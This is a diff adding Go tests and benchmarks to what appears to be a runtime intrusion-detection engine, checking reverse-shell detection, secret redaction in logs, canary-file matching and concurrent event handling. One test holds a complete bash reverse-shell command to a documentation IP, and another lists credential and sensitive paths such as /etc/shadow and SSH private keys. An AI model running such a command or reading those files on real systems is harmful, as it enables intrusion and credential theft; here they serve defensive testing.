@@ -7,12 +7,43 @@ import (
 	"os"
 	"path/filepath"
 	"runtime"
+	"strconv"
 	"strings"
 	"sync"
+	"sync/atomic"
 	"testing"
+	"time"
 
 	"github.com/lilfrogdev/vulnfrog/internal/models"
 )
+
+func BenchmarkEvaluateEvent(b *testing.B) {
+	for name, sample := range map[string]models.RuntimeEvent{
+		"benign_exec":   {Kind: models.RuntimeKindExec, Comm: "ls", Exe: "/usr/bin/ls", Args: "ls -la"},
+		"reverse_shell": {Kind: models.RuntimeKindExec, Comm: "bash", Args: "bash -i"},
+		"file_open":     {Kind: models.RuntimeKindFileOpen, Comm: "cat", FilePath: "/etc/shadow"},
+	} {
+		b.Run(name, func(b *testing.B) {
+			for b.Loop() {
+				evt := sample
+				EvaluateEvent(&evt)
+			}
+		})
+	}
+}
+
+func BenchmarkBehavioralIngest(b *testing.B) {
+	e := NewBehavioralEngine()
+	var worker atomic.Uint64
+	now := time.Now()
+	evt := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "whoami"}
+	b.RunParallel(func(pb *testing.PB) {
+		host := "host-" + strconv.FormatUint(worker.Add(1)%8, 10)
+		for pb.Next() {
+			e.ObserveRuntime(host, evt, nil, nil, now)
+		}
+	})
+}
 
 func TestEncodeRingRecordLayout(t *testing.T) {
 	rec := RingRecord{
@@ -517,4 +548,125 @@ func TestSensorDeliveryDroppedSeparateFromCaptureDropped(t *testing.T) {
 	if st.DeliveryDropped != 3 {
 		t.Fatalf("DeliveryDropped = %d, want 3", st.DeliveryDropped)
 	}
+}
+
+func TestOpenatAllowedPrefixesCoversDetectorPathsAndCustomCanaries(t *testing.T) {
+	base := openatAllowedPrefixes(nil)
+	required := []string{
+		"/etc/shadow",
+		"/etc/gshadow",
+		"/etc/security/opasswd",
+		"/root/.ssh/id_rsa",
+		"/home/alice/.ssh/id_ed25519",
+		"/var/run/docker.sock",
+		"/run/docker.sock",
+		"/run/containerd/containerd.sock",
+		"/tmp/payload",
+		"/dev/shm/drop",
+		"/memfd:elf",
+	}
+	for _, p := range required {
+		matched := false
+		for _, prefix := range base {
+			if strings.HasPrefix(p, prefix) {
+				matched = true
+				break
+			}
+		}
+		if !matched {
+			t.Fatalf("detector path %q not covered by openatAllowedPrefixes: %v", p, base)
+		}
+	}
+
+	custom := openatAllowedPrefixes([]string{"/opt/traps/honeypot.txt"})
+	foundCustom := false
+	for _, prefix := range custom {
+		if strings.HasPrefix("/opt/traps/honeypot.txt", prefix) {
+			foundCustom = true
+			break
+		}
+	}
+	if !foundCustom {
+		t.Fatalf("custom canary prefix missing from %v", custom)
+	}
+
+	many := make([]string, 0, 20)
+	for i := 0; i < 20; i++ {
+		many = append(many, "/srv/custom-"+strconv.Itoa(i)+"/trap")
+	}
+	if fallback := openatAllowedPrefixes(many); len(fallback) != 1 || fallback[0] != "/" {
+		t.Fatalf(">16 custom canaries must fall back to [\"/\"], got %v", fallback)
+	}
+}
+
+func TestEvaluateEventCanaryAndEventToLogEventRedaction(t *testing.T) {
+	evt := models.RuntimeEvent{
+		Kind:     models.RuntimeKindExec,
+		Comm:     "bash",
+		Exe:      "/usr/bin/bash",
+		Args:     "bash -i >& /dev/tcp/198.51.100.10/4444 0>&1 --token=vfk_supersecret1234567890",
+		HostID:   "h1",
+		Hostname: "web-1",
+	}
+	match, ok := EvaluateEvent(&evt)
+	if !ok || match.RuleID != RuleReverseShell {
+		t.Fatalf("EvaluateEvent reverse shell = (%+v, %v), want %s", match, ok, RuleReverseShell)
+	}
+	logEvt := EventToLogEvent(evt)
+	if strings.Contains(logEvt.Message, "vfk_supersecret") || strings.Contains(logEvt.Fields["args"], "vfk_supersecret") {
+		t.Fatalf("EventToLogEvent leaked secret: msg=%q args=%q", logEvt.Message, logEvt.Fields["args"])
+	}
+
+	canaryEvt := models.RuntimeEvent{Kind: models.RuntimeKindFileOpen, Comm: "cat", FilePath: "/opt/./traps/secret"}
+	if _, canary, matched := EvaluateCanaryAccess(&canaryEvt, []string{"/opt/traps"}); !matched || canary != "/opt/traps" {
+		t.Fatalf("EvaluateCanaryAccess non-canonical = (%q, %v), want /opt/traps", canary, matched)
+	}
+}
+
+func TestBehavioralEngineRingWraparoundAndConcurrentShards(t *testing.T) {
+	e := NewBehavioralEngine()
+	base := time.Date(2026, 4, 10, 12, 0, 0, 0, time.UTC)
+
+	// Push 600 recon events into one host to verify circular ring growth and wraparound beyond 512.
+	for i := 0; i < 600; i++ {
+		e.ObserveRuntime("h_ring", models.RuntimeEvent{
+			Kind:      models.RuntimeKindExec,
+			UID:       1000,
+			Comm:      "whoami",
+			Timestamp: base.Add(time.Duration(i) * time.Millisecond),
+		}, nil, nil, base.Add(time.Duration(i)*time.Millisecond))
+	}
+	e.mu.RLock()
+	h := e.hosts["h_ring"]
+	e.mu.RUnlock()
+	if h == nil {
+		t.Fatal("h_ring missing from BehavioralEngine")
+	}
+	h.mu.Lock()
+	count, capLen := h.count, len(h.events)
+	h.mu.Unlock()
+	if count != maxEventsPerHost || capLen != maxEventsPerHost {
+		t.Fatalf("ring count=%d len=%d, want %d", count, capLen, maxEventsPerHost)
+	}
+
+	// Hammer 16 hosts across 8 concurrent goroutines including sweep ticks under -race.
+	var wg sync.WaitGroup
+	for g := 0; g < 8; g++ {
+		wg.Add(1)
+		go func(worker int) {
+			defer wg.Done()
+			for i := 0; i < 80; i++ {
+				ts := base.Add(time.Duration(i) * 50 * time.Millisecond)
+				host := "shard-" + strconv.Itoa((worker+i)%16)
+				e.ObserveRuntime(host, models.RuntimeEvent{
+					Kind:      models.RuntimeKindExec,
+					UID:       uint32(1000 + worker),
+					Comm:      "curl",
+					Args:      "curl https://example.invalid",
+					Timestamp: ts,
+				}, nil, nil, ts)
+			}
+		}(g)
+	}
+	wg.Wait()
 }
